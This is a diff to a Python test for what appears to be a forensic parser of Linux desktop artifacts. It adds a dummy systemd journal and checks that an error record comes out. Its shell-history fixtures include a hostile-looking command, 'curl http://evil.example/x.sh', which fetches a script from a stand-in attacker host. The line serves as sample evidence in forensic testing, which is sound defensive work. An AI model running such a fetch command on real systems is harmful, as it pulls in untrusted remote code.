@@ -28,6 +28,8 @@ def test_linux_desktop_ai_proxy_and_foxmail_artifacts(tmp_path):
     (root / "home/lha/.bash_history").write_text('#1700000100\nveracrypt secret.vc\n', encoding="utf-8")
     fish_dir = root / "home/lha/.local/share/fish"; fish_dir.mkdir(parents=True)
     (fish_dir / "fish_history").write_text('- cmd: kubectl delete pod x\n  when: 1700000120\n', encoding="utf-8")
+    journal_dir = root / "var/log/journal/test"; journal_dir.mkdir(parents=True)
+    (journal_dir / "system.journal").write_bytes(b"not-a-real-journal")
     conn = sqlite3.connect(root / "home/lha/.config/google-chrome/Default/History")
     conn.execute("create table urls(id integer,url text,title text,visit_count integer,typed_count integer,last_visit_time integer,hidden integer)")
     conn.execute("insert into urls values(1,?,?,?,0,13350000000000000,0)",("https://example.com","Example",2))
@@ -57,4 +59,6 @@ def test_linux_desktop_ai_proxy_and_foxmail_artifacts(tmp_path):
     shell_rows=[row for row in config_rows if row.get("config_type")=="shell_history"]
     assert any(row.get("command")=="curl http://evil.example/x.sh" and row.get("timestamp_utc")=="2023-11-14T22:13:20+00:00" for row in shell_rows)
     assert any(row.get("command")=="veracrypt secret.vc" and row.get("timestamp_utc")=="2023-11-14T22:15:00+00:00" for row in shell_rows) 
-    assert any(row.get("command")=="kubectl delete pod x" and row.get("timestamp_utc")=="2023-11-14T22:15:20+00:00" for row in shell_rows)
+    assert any(row.get("command")=="kubectl delete pod x" and row.get("timestamp_utc")=="2023-11-14T22:15:20+00:00" for row in shell_rows) 
+    journal_rows=[json.loads(line) for line in (output / "linux_journal.jsonl").read_text().splitlines() if line.strip()]
+    assert journal_rows and journal_rows[0]["record_type"]=="systemd_journal_error"
